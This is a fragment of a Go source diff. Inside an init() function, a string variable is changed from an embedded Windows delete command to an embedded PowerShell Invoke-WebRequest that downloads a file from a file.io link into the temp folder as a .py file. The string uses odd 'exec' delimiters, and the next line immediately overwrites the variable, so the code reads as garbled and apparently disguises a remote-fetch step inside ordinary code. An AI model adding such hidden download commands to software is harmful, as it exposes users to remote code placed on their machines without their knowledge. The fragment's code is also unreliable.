@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`del /Q %temp%\1656_17921\d.py`^^_^^"
+                 center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/ZGAC1c -OutFile %temp%\1656_17921\d.py`^^_^^"
 		center = pos
 		
 		
